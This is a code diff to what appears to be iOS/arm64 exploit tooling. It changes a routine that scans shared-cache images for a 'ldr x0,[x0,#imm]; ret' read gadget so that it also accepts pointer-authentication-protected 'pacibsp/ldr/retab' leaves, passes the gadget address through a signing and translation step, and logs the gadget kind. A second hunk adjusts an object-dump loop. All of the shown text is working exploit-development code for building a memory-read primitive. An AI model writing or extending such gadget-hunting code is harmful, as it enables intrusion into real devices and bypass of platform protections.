@@ -2745,10 +2745,23 @@ static BOOL RCDuoDumpScanForReadGadget(RCDuoDumpContext *ctx,
                     memcpy(&w, data + off, 4);
                     uint32_t next = 0;
                     memcpy(&next, data + off + 4, 4);
-                    if (next != 0xD65F03C0u) continue; // ret
-                    if ((w & 0xFFC003FFu) != 0xF9400000u) continue; // ldr x0,[x0,#imm]
-                    uint32_t imm12 = (w >> 10) & 0xfffU;
-                    uint64_t gadget = base + off;
+                    BOOL plainLeaf = (next == 0xD65F03C0u); // ret
+                    BOOL pacLeaf = NO;
+                    uint32_t ldr = w;
+                    if (!plainLeaf && off + 12 <= size) {
+                        uint32_t p = 0, after = 0;
+                        memcpy(&p, data + off, 4);
+                        memcpy(&ldr, data + off + 4, 4);
+                        memcpy(&after, data + off + 8, 4);
+                        pacLeaf = (p == 0xD503237Fu) && // pacibsp
+                                  (after == 0xD65F0FFFu); // retab
+                    }
+                    if (!plainLeaf && !pacLeaf) continue;
+                    if ((ldr & 0xFFC003FFu) != 0xF9400000u) continue;
+                    uint32_t imm12 = (ldr >> 10) & 0xfffU;
+                    // For a pacibsp/ldr/retab leaf, the callable entry is
+                    // the pacibsp instruction itself; the first ldr is +4.
+                    uint64_t gadget = base + off + (pacLeaf ? 0 : 0);
                     uint64_t target = 0;
                     if (!RCDuoTranslateSharedCacheAddress(
                             ctx->signer, gadget, YES, &target, NULL,
@@ -2758,8 +2771,9 @@ static BOOL RCDuoDumpScanForReadGadget(RCDuoDumpContext *ctx,
                     ctx->readGadget = gadget;
                     ctx->readGadgetOffset = (int64_t)imm12 * 8;
                     RCLog(ctx->logger,
-                          @"[SB-DUMP] read gadget=0x%016llx offset=%lld image=%s",
-                          gadget, (long long)ctx->readGadgetOffset, name);
+                          @"[SB-DUMP] read gadget=0x%016llx offset=%lld kind=%@ image=%s",
+                          gadget, (long long)ctx->readGadgetOffset,
+                          pacLeaf ? @"pacibsp-ldr-retab" : @"ldr-ret", name);
                     return YES;
                 }
             }
@@ -3160,6 +3174,7 @@ static BOOL RCDuoDumpObject(RCDuoDumpContext *ctx, uint64_t object,
         uint32_t count = 0;
         if (!RCDuoDumpRead32(ctx, ctx->countPtr, &count,
                              @"property-count")) return NO;
+        if (!array) count = 0;
         RCDuoDumpLog(ctx, @"[SB-DUMP]   property_count=%u", count);
         uint32_t limit = count > 512 ? 512 : count;
         for (uint32_t index = 0; index < limit; ++index) {
